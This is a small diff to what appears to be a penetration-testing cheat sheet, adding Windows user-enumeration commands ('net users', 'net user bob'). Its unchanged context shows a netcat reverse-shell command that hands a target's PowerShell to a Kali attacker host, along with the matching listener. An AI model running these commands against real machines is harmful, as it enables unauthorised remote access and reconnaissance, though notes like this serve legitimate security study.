@@ -30,5 +30,8 @@ nc.exe kali port -e powershell
 rlwrap nc -nvlp 4242
 ```
 
-### Listing Users on the box
+### Listing Users
+##### list all
 `net users`
+##### get details
+`net user bob`
